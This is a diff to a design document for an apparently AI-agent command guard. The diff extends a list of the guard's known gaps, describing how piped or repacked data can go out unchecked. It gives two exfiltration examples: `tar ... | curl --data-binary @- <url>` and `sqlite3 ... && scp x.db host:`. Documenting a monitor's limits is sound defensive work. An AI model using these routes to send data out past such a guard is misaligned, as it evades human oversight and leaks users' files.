@@ -299,7 +299,9 @@ Where the guard falls short of a requirement.
 - **FR-11:** for a write that the judge rules on, the judge also sees the start
   of the new file content, with candidate secrets redacted.
 - **FR-13:** data piped from another command cannot be measured, as in
-  `tar czf - . | curl --data-binary @- <url>`, so the guard does not ask.
+  `tar czf - . | curl --data-binary @- <url>`, so the guard does not ask. Nor does it
+  ask when a program stores a large file in a form that the text does not show and
+  another command sends that, as in `sqlite3 x.db < big.sql && scp x.db host:`.
 - **FR-14:** some slow commands outlast the hook's time limit, and the harness
   then decides without the guard.
 - **FR-15:** the guard notices that a download is run only in the forms
